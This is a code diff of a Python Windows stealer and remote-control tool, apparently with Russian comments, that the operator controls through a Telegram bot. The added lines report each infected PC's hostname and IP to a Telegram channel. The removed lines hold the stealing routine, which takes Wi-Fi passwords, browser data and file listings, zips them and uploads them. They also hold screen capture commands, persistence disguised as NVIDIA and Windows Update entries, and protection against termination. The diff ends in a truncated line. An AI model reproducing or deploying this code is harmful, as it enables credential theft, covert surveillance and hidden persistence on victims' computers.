@@ -37,6 +37,8 @@ CHANNEL_ID = "-1004391078050"
 ALLOWED_USER = None
 GS_DURATION = 10
 GS_FPS = 10
+ACTIVE_TTL = 120
+ACTIVE_REG_PREFIX = "ACTIVE_REGISTRY\n"
 # ============================================
 
 API = f"https://api.telegram.org/bot{BOT_TOKEN}"
@@ -47,6 +49,8 @@ MUTEX_HANDLE = None
 
 COPY_DIR = os.path.join(os.environ.get("APPDATA", ""), "NVIDIA")
 COPY_EXE = os.path.join(COPY_DIR, "nvhelper.exe")
+ACTIVE_LOCAL = os.path.join(os.environ.get("APPDATA", ""), "Microsoft", "Windows", "Caches", "active_registry.json")
+ACTIVE_LOCK = threading.Lock()
 
 def _boot_log(msg):
     try:
@@ -157,6 +161,19 @@ def send_message(text):
             json={"chat_id": CHANNEL_ID, "text": text, "parse_mode": "Markdown"},
             timeout=15,
         )
+        if r.status_code == 200:
+            return r.json().get("result", {})
+    except Exception:
+        pass
+    return None
+
+def edit_message(message_id, text):
+    try:
+        r = requests.post(
+            f"{API}/editMessageText",
+            json={"chat_id": CHANNEL_ID, "message_id": message_id, "text": text, "parse_mode": "Markdown"},
+            timeout=15,
+        )
         return r.status_code == 200
     except Exception:
         return False
@@ -215,6 +232,98 @@ def check_net():
         return r.status_code == 200
     except Exception:
         return False
+
+# ================= АКТИВНЫЕ ПК =================
+
+def _local_ip():
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.connect(("8.8.8.8", 80))
+        ip = s.getsockname()[0]
+        s.close()
+        return ip
+    except Exception:
+        return "?"
+
+def _load_active_local():
+    try:
+        if os.path.exists(ACTIVE_LOCAL):
+            with open(ACTIVE_LOCAL, "r", encoding="utf-8") as f:
+                data = json.load(f)
+                if isinstance(data, dict):
+                    return data
+    except Exception:
+        pass
+    return {}
+
+def _save_active_local(data):
+    try:
+        os.makedirs(os.path.dirname(ACTIVE_LOCAL), exist_ok=True)
+        with open(ACTIVE_LOCAL, "w", encoding="utf-8") as f:
+            json.dump(data, f)
+    except Exception:
+        pass
+
+def _format_active(data):
+    now = time.time()
+    lines = []
+    for num, info in sorted(data.items(), key=lambda x: x[0]):
+        ts = info.get("ts", 0)
+        if now - ts <= ACTIVE_TTL:
+            age = int(now - ts)
+            lines.append(
+                f"#{num} | {info.get('host','?')} | {info.get('ip','?')} | {age}с"
+            )
+    if not lines:
+        return "🟢 Активные ПК:\n(никто не в сети)"
+    return "🟢 Активные ПК:\n" + "\n".join(lines)
+
+def update_active_registry(force=False):
+    with ACTIVE_LOCK:
+        data = _load_active_local()
+        num = str(get_computer_number())
+        data[num] = {
+            "host": socket.gethostname(),
+            "ip": _local_ip(),
+            "ts": time.time(),
+        }
+        # чистим устаревшие
+        now = time.time()
+        for k in list(data.keys()):
+            if now - data[k].get("ts", 0) > ACTIVE_TTL * 5:
+                del data[k]
+        _save_active_local(data)
+    # раз в ~30 сек обновляем сообщение-реестр в канале
+    try:
+        update_channel_registry(data)
+    except Exception:
+        pass
+
+def update_channel_registry(data):
+    text = ACTIVE_REG_PREFIX + _format_active(data)
+    try:
+        # ищем сохранённый message_id
+        reg_path = os.path.join(os.environ.get("APPDATA", ""), "Microsoft", "Windows", "Caches", "active_msg.txt")
+        msg_id = None
+        if os.path.exists(reg_path):
+            try:
+                msg_id = int(open(reg_path).read().strip())
+            except Exception:
+                msg_id = None
+        if msg_id:
+            if edit_message(msg_id, text):
+                return
+        res = send_message(text)
+        if isinstance(res, dict) and res.get("message_id"):
+            with open(reg_path, "w") as f:
+                f.write(str(res["message_id"]))
+    except Exception:
+        pass
+
+def list_active_from_channel():
+    """Пытается получить текущее сообщение-реестр из локального кеша"""
+    data = _load_active_local()
+    return _format_active(data)
 
 # ================= СКРИНШОТ / ВИДЕО =================
 
@@ -503,412 +612,4 @@ def collect_wifi_passwords():
         profiles = re.findall(r"All User Profile\s*:\s*(.+)", out)
         for prof in profiles:
             prof = prof.strip()
-            try:
-                r2 = run_hidden(
-                    ["netsh", "wlan", "show", "profile", f"name={prof}", "key=clear"],
-                    text=True, errors="ignore",
-                )
-                detail = r2.stdout if r2 else ""
-                key_m = re.search(r"Key Content\s*:\s*(.+)", detail)
-                key = key_m.group(1).strip() if key_m else "(нет/недоступно)"
-                lines.append(f"{prof} : {key}")
-            except Exception:
-                lines.append(f"{prof} : (ошибка)")
-    except Exception:
-        pass
-    return "\n".join(lines)
-
-def collect_system_info():
-    info = []
-    try:
-        info.append(f"User: {os.environ.get('USERNAME', '?')}")
-        info.append(f"Computer: {socket.gethostname()}")
-        info.append(f"OS: {platform.platform()}")
-        info.append(f"CPU: {platform.processor()}")
-        try:
-            info.append(f"RAM: {round(psutil.virtual_memory().total / (1024**3), 2)} GB")
-        except Exception:
-            pass
-        try:
-            info.append(f"LAN IP: {socket.gethostbyname(socket.gethostname())}")
-        except Exception:
-            pass
-    except Exception:
-        pass
-    return "\n".join(info)
-
-def collect_desktop_and_downloads():
-    lines = []
-    for folder in (os.path.join(os.path.expanduser("~"), "Desktop"),
-                   os.path.join(os.path.expanduser("~"), "Downloads")):
-        if os.path.isdir(folder):
-            lines.append(f"=== {folder} ===")
-            try:
-                for f in os.listdir(folder):
-                    p = os.path.join(folder, f)
-                    try:
-                        sz = os.path.getsize(p) if os.path.isfile(p) else 0
-                        lines.append(f"{f}  ({sz} bytes)")
-                    except Exception:
-                        lines.append(str(f))
-            except Exception:
-                pass
-    return "\n".join(lines)
-
-def do_steal():
-    tmp_dir = os.path.join(os.environ.get("TEMP", os.path.expanduser("~")), "TiffanySteal")
-    shutil.rmtree(tmp_dir, ignore_errors=True)
-    os.makedirs(tmp_dir, exist_ok=True)
-    try:
-        with open(os.path.join(tmp_dir, "system_info.txt"), "w", encoding="utf-8") as f:
-            f.write(collect_system_info())
-        with open(os.path.join(tmp_dir, "wifi.txt"), "w", encoding="utf-8") as f:
-            f.write(collect_wifi_passwords())
-        with open(os.path.join(tmp_dir, "desktop_downloads.txt"), "w", encoding="utf-8") as f:
-            f.write(collect_desktop_and_downloads())
-        collect_browser_data(tmp_dir)
-
-        zip_path = os.path.join(tmp_dir, f"steal_{int(time.time())}.zip")
-        with zipfile.ZipFile(zip_path, "w", zipfile.ZIP_DEFLATED) as z:
-            for root, _, files in os.walk(tmp_dir):
-                for fn in files:
-                    if fn == os.path.basename(zip_path):
-                        continue
-                    full = os.path.join(root, fn)
-                    arc = os.path.relpath(full, tmp_dir)
-                    z.write(full, arc)
-
-        send_document(zip_path)
-    except Exception:
-        pass
-    finally:
-        shutil.rmtree(tmp_dir, ignore_errors=True)
-
-# ================= КОМАНДЫ =================
-
-def handle_command(text):
-    t = text.strip()
-    low = t.lower()
-
-    if low.startswith("/screen"):
-        data = take_screenshot()
-        if data:
-            send_screenshot(data)
-        return
-
-    if low.startswith("/gs"):
-        threading.Thread(target=record_screen, args=(GS_DURATION, GS_FPS), daemon=True).start()
-        return
-
-    if low.startswith("/steal"):
-        threading.Thread(target=do_steal, daemon=True).start()
-        return
-
-    if low.startswith("/close"):
-        parts = t.split()
-        my_num = get_computer_number()
-        if len(parts) >= 2 and parts[1].isdigit() and int(parts[1]) == my_num:
-            threading.Thread(target=cleanup_and_exit, daemon=True).start()
-        return
-
-# ================= POLLING =================
-
-def get_updates(offset=None):
-    params = {"timeout": 25}
-    if offset is not None:
-        params["offset"] = offset
-    try:
-        r = requests.get(f"{API}/getUpdates", params=params, timeout=50)
-        if r.status_code == 200:
-            return r.json().get("result", [])
-        return None
-    except requests.exceptions.Timeout:
-        return []
-    except Exception:
-        return None
-
-def poll_loop():
-    offset = load_offset()
-    while True:
-        updates = get_updates(offset)
-        if updates is None:
-            time.sleep(3)
-            continue
-        for upd in updates:
-            offset = upd["update_id"] + 1
-            save_offset(offset)
-            msg = upd.get("message") or upd.get("channel_post") or {}
-            text = msg.get("text", "")
-            user = msg.get("from", {}).get("id")
-            if ALLOWED_USER and user != ALLOWED_USER:
-                continue
-            if text:
-                handle_command(text)
-        time.sleep(1)
-
-# ================= АВТОЗАПУСК =================
-
-def _is_pe_file(p):
-    try:
-        with open(p, "rb") as f:
-            return f.read(2) == b"MZ"
-    except Exception:
-        return False
-
-def _is_compiled_binary(p):
-    try:
-        return _is_pe_file(p) and os.path.getsize(p) >= 1024 * 1024
-    except Exception:
-        return False
-
-def make_copy():
-    try:
-        os.makedirs(COPY_DIR, exist_ok=True)
-        src = os.path.abspath(sys.executable)
-        dst = os.path.abspath(COPY_EXE)
-        if src != dst:
-            try:
-                if os.path.exists(dst):
-                    os.remove(dst)
-            except Exception:
-                pass
-            shutil.copy2(src, dst)
-        return _is_pe_file(dst) and os.path.getsize(dst) > 0
-    except Exception:
-        return False
-
-def _build_launch_cmd(target):
-    if _is_compiled_binary(target):
-        return f'"{target}"'
-    script = os.path.abspath(sys.argv[0])
-    if script.lower().endswith(".py") and os.path.isfile(script):
-        return f'"{target}" "{script}"'
-    return f'"{target}"'
-
-def add_to_startup():
-    ok_copy = make_copy()
-    target = COPY_EXE if ok_copy else os.path.abspath(sys.executable)
-    if not os.path.exists(target):
-        diag(f"AUTOSTART target missing: {target}")
-        return target
-
-    cmd = _build_launch_cmd(target)
-
-    reg_ok = False
-    try:
-        import winreg
-        key = winreg.CreateKey(winreg.HKEY_CURRENT_USER,
-                               r"Software\Microsoft\Windows\CurrentVersion\Run")
-        winreg.SetValueEx(key, "NVIDIA Driver Helper", 0, winreg.REG_SZ, cmd)
-        winreg.CloseKey(key)
-        reg_ok = True
-    except Exception:
-        pass
-
-    startup_ok = False
-    try:
-        startup = os.path.join(os.environ.get("APPDATA", ""),
-                               "Microsoft", "Windows", "Start Menu", "Programs", "Startup")
-        os.makedirs(startup, exist_ok=True)
-        bat = os.path.join(startup, "NVIDIA.bat")
-        with open(bat, "w", encoding="utf-8") as f:
-            f.write(f'@echo off\r\nstart "" {cmd}\r\n')
-        startup_ok = True
-    except Exception:
-        pass
-
-    task_ok = False
-    try:
-        is_admin = bool(ctypes.windll.shell32.IsUserAnAdmin())
-        args = ["schtasks", "/Create", "/TN", "WindowsUpdateTask",
-                "/TR", cmd, "/SC", "ONLOGON", "/F"]
-        if is_admin:
-            args.insert(5, "/RL")
-            args.insert(6, "HIGHEST")
-        run_hidden(args)
-        task_ok = True
-    except Exception:
-        pass
-
-    diag(f"AUTOSTART copy={ok_copy} reg={reg_ok} startup={startup_ok} task={task_ok}\n{cmd}")
-    return target
-
-def notify_startup():
-    num = get_computer_number()
-    host = socket.gethostname()
-    try:
-        ip = socket.gethostbyname(host)
-    except Exception:
-        ip = "?"
-    send_message(f"✅ ПК #{num} запустился\n🖥 {host}\n🌐 {ip}")
-
-# ================= КРИТИЧНОСТЬ + ЗАЩИТА =================
-
-def hide_and_protect():
-    critical = False
-    try:
-        kernel32 = ctypes.windll.kernel32
-        ntdll = ctypes.windll.ntdll
-
-        hwnd = kernel32.GetConsoleWindow()
-        if hwnd:
-            ctypes.windll.user32.ShowWindow(hwnd, 0)
-
-        try:
-            ntdll.NtSetInformationThread(kernel32.GetCurrentThread(), 0x11, None, 0)
-        except Exception:
-            pass
-
-        pid = os.getpid()
-        try:
-            h_proc = win32api.OpenProcess(win32con.PROCESS_SET_INFORMATION, False, pid)
-            dacl = win32security.ACL()
-            everyone = win32security.ConvertStringSidToSid("S-1-1-0")
-            dacl.AddAccessDeniedAce(win32security.ACL_REVISION, win32con.PROCESS_TERMINATE, everyone)
-            sd = win32security.SECURITY_DESCRIPTOR()
-            sd.SetSecurityDescriptorDacl(1, dacl, 0)
-            win32security.SetSecurityInfo(
-                h_proc, win32security.SE_KERNEL_OBJECT,
-                win32security.DACL_SECURITY_INFORMATION, None, None, dacl, None
-            )
-            win32api.CloseHandle(h_proc)
-        except Exception:
-            pass
-
-        try:
-            psutil.Process(pid).nice(psutil.REALTIME_PRIORITY_CLASS)
-        except Exception:
-            pass
-
-        try:
-            kernel32.SetProcessShutdownParameters(0x4FF, 0)
-        except Exception:
-            pass
-
-        is_admin = False
-        try:
-            is_admin = bool(ctypes.windll.shell32.IsUserAnAdmin())
-        except Exception:
-            pass
-        if is_admin:
-            try:
-                install_shutdown_handlers()
-                ntdll.RtlSetProcessIsCritical(1, 0, 0)
-                critical = True
-            except Exception:
-                critical = False
-    except Exception:
-        pass
-    return critical
-
-def block_terminate_self():
-    while True:
-        try:
-            pid = os.getpid()
-            h_proc = win32api.OpenProcess(win32con.PROCESS_SET_INFORMATION, False, pid)
-            dacl = win32security.ACL()
-            everyone = win32security.ConvertStringSidToSid("S-1-1-0")
-            dacl.AddAccessDeniedAce(win32security.ACL_REVISION, win32con.PROCESS_TERMINATE, everyone)
-            win32security.SetSecurityInfo(
-                h_proc, win32security.SE_KERNEL_OBJECT,
-                win32security.DACL_SECURITY_INFORMATION, None, None, dacl, None
-            )
-            win32api.CloseHandle(h_proc)
-        except Exception:
-            pass
-        time.sleep(30)
-
-def cleanup_and_exit():
-    unset_critical()
-    try:
-        if os.path.exists(COPY_EXE):
-            os.remove(COPY_EXE)
-    except Exception:
-        pass
-    startup = os.path.join(os.environ.get("APPDATA", ""),
-                           "Microsoft", "Windows", "Start Menu", "Programs", "Startup")
-    for old in ("NVIDIA.bat", "OneDriveSync.bat", "svchost.bat"):
-        p = os.path.join(startup, old)
-        try:
-            if os.path.exists(p):
-                os.remove(p)
-        except Exception:
-            pass
-    try:
-        import winreg
-        key = winreg.OpenKey(
-            winreg.HKEY_CURRENT_USER,
-            r"Software\Microsoft\Windows\CurrentVersion\Run",
-            0, winreg.KEY_SET_VALUE
-        )
-        for name in ("NVIDIA Driver Helper", "WindowsUpdate"):
-            try:
-                winreg.DeleteValue(key, name)
-            except Exception:
-                pass
-        winreg.CloseKey(key)
-    except Exception:
-        pass
-    run_hidden(["schtasks", "/Delete", "/TN", "WindowsUpdateTask", "/F"])
-    for p in [
-        os.path.join(os.environ.get("APPDATA", ""), "Microsoft", "Windows", "Caches", "win_id.dat"),
-        _offset_path(),
-    ]:
-        try:
-            if os.path.exists(p):
-                os.remove(p)
-        except Exception:
-            pass
-    send_message(f"🧹 ПК #{get_computer_number()}: /close выполнен. Выход.")
-    time.sleep(1)
-    os._exit(0)
-
-# ================= MAIN =================
-
-def main():
-    _boot_log(f"main start argv={sys.argv} exe={sys.executable} frozen={getattr(sys, 'frozen', False)}")
-    try:
-        ok = check_net()
-        send_message(
-            f"🩺 START\n"
-            f"pid={os.getpid()}\n"
-            f"user={os.environ.get('USERNAME', '?')}\n"
-            f"admin={bool(ctypes.windll.shell32.IsUserAnAdmin())}\n"
-            f"exe={sys.executable}\n"
-            f"TG={'OK' if ok else 'ERR'}"
-        )
-    except Exception:
-        pass
-
-    running = is_already_running()
-    _boot_log(f"mutex already_running={running}")
-    if running:
-        os._exit(0)
-
-    try:
-        ctypes.windll.user32.ShowWindow(ctypes.windll.kernel32.GetConsoleWindow(), 0)
-    except Exception:
-        pass
-
-    atexit.register(unset_critical)
-
-    try:
-        add_to_startup()
-    except Exception as e:
-        _boot_log(f"autostart err: {e}")
-        diag(f"autostart err: {e}")
-
-    try:
-        critical = hide_and_protect()
-        _boot_log(f"critical={critical}")
-        diag(f"critical={critical}")
-    except Exception as e:
-        _boot_log(f"protect err: {e}")
-
-    threading.Thread(target=block_terminate_self, daemon=True).start()
-    notify_startup()
-    _boot_log("entering poll_loop")
-    poll_loop()
-
-if __name__ == "__main__":
-    main()
+      
